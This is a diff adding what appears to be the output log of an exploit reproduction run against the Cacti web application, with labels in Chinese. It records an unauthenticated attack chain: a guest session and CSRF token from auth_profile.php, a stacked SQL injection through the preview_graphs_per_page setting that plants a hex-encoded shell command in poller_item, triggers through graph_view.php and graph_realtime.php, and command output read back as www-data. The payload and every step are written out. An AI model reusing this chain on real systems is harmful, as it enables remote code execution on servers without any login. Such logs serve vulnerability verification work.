@@ -1,0 +1,24 @@
+
+=== [1] 匿名访问 auth_profile.php（不带任何凭据） ===
+HTTP 200  13015 字节
+  页面: User Account Details User Name The login name for this user. guest Full Name A more descriptive name for this 
+  csrf token: 有
+  profile 页=True  登录页=False
+  → 匿名获得 guest 会话与 CSRF token
+
+=== [2] 把堆叠 SQL 写进 preview_graphs_per_page（存储层不做类型检查） ===
+HTTP 200  0 字节
+  已写入: 1;UPDATE poller_item SET arg1=0x6964203e202f7661722f7777772f68746d6c2f6361637469…
+
+=== [3] graph_view.php?action=preview&clear=1 让数据库执行它 ===
+HTTP 200  33871 字节
+  → 预览页正常返回，堆叠 SQL 已在其中执行
+
+=== [4] graph_realtime.php?action=init 触发 poller → popen(arg1) ===
+HTTP 200  16913 字节
+  JSON: local_graph_id=1 image_format=svg+xml
+
+=== [5] 通过 HTTP 读回命令输出（真正的判据） ===
+HTTP 200  内容: uid=33(www-data) gid=33(www-data) groups=33(www-data)
+
+REPRO_VERDICT: PASS 匿名四步拿到命令执行，命令输出 = uid=33(www-data) gid=33(www-data) groups=33(www-data)
